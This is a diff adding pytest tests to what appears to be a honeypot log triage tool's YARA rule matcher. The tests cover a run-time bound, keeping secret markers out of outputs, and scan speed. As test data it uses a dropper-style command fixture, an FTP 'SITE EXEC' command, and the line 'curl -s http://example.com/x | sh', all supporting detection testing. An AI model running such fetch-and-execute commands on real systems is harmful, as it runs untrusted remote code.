@@ -511,6 +511,20 @@ def test_text_scanning_can_be_turned_off_and_is_bounded(tmp_path):
     assert "yara" not in out
 
 
+def test_text_scanning_stops_at_the_run_time_bound(tmp_path, monkeypatch):
+    log, state, _ = _stage(tmp_path)
+    write_log(log, [_command(DROPPER_CMD, task=f"t{i}", minutes=0.1 + i / 100)
+                    for i in range(5)])
+    # An injected clock: each reading is a day later, so the run's time bound has passed by
+    # the second line, and that line waits for the next call.
+    ticks = iter(range(0, 10**9, 86_400))
+    monkeypatch.setattr(rulematch.time, "monotonic", lambda: next(ticks))
+    out = rulematch.run(RulesSettings(enabled=True), state, log, rules=_no_sigma(),
+                        yara_rules=ruleset(DROPPER), now=LATER)
+    assert out["lines"] == 1 and out["more_pending"] and out["time_bound"]
+    assert out["yara"]["texts"] == 1 and out["yara"]["text_matches"] == 1
+
+
 def test_a_text_scan_cut_short_is_stored_as_incomplete(tmp_path):
     log, state, _ = _stage(tmp_path)
     write_log(log, [_command("a" * 4000)])
@@ -684,7 +698,15 @@ def test_a_marker_in_a_rule_or_a_file_never_leaves_the_matcher(tmp_path, caplog,
     rules = ruleset(marked, broken)
     rules.status = [{"source_id": "test-yara", "stale": False, "fetched_at": None,
                      "last_error": False}]
-    tree, log, state, out = _triaged(tmp_path, ftp_upload(ip=SRC, sha=sha), q, rules)
+    # The marker also arrives in a typed command, which the rule matches as text. Triage
+    # shows typed commands by design, so that exact string is set aside below; the marker
+    # must appear nowhere else.
+    typed = f"SITE EXEC {marker} {content_marker}"
+    events = ftp_upload(ip=SRC, sha=sha) + [
+        trap_event("ftp", "command", SRC, "ftp-1", minutes=0.3,
+                   data={"cmd": "SITE", "input": typed})]
+    tree, log, state, out = _triaged(tmp_path, events, q, rules)
+    assert out["yara"]["stored"] == 1 and out["yara"]["text_matches"] == 1
     outputs = [out]
     status = rulematch.status(_settings(q), state, log, rules=_no_sigma(), yara_rules=rules,
                               now=LATER)
@@ -699,11 +721,14 @@ def test_a_marker_in_a_rule_or_a_file_never_leaves_the_matcher(tmp_path, caplog,
         outputs.append(body)
     text = json.dumps(outputs, default=str)
     assert "Marked upload" in text                     # not vacuous
+    assert any(m["format"] == "yara" and m["kind"] == "event"
+               for m in record.model_dump()["rule_matches"])
+    text = text.replace(typed, "")
     for secret in (marker, content_marker):
         assert secret not in text
         for p in [*state.rglob("*"), *tree.root.rglob("*")]:
             if p.is_file():
-                assert secret.encode() not in p.read_bytes(), p
+                assert secret.encode() not in p.read_bytes().replace(typed.encode(), b""), p
         assert secret not in caplog.text
     o, e = capfd.readouterr()
     assert marker not in o + e and content_marker not in o + e
@@ -730,6 +755,15 @@ def test_five_hundred_rules_against_a_one_mib_file():
     # Measured on a 2026 Mac: about 0.2 s to compile and 0.01 s to scan; ten times head room
     # and more.
     assert loaded < 10.0 and scanned < 5.0, (loaded, scanned)
+    # Event text, which every new line pays: a field at max_event_chars, a hundred times.
+    field = ("curl -s http://example.com/x | sh; needle-0007 " * 100)[:4096].encode()
+    began = time.monotonic()
+    for _ in range(100):
+        found, complete = rules.scan(field, text=True)
+    per_text = (time.monotonic() - began) / 100
+    assert complete and "Rule_7" in {m.rule_id for m in found}
+    # Measured on a 2026 Mac: well under a millisecond per field; ten times head room and more.
+    assert per_text < 0.05, per_text
 
 
 @pytest.mark.slow
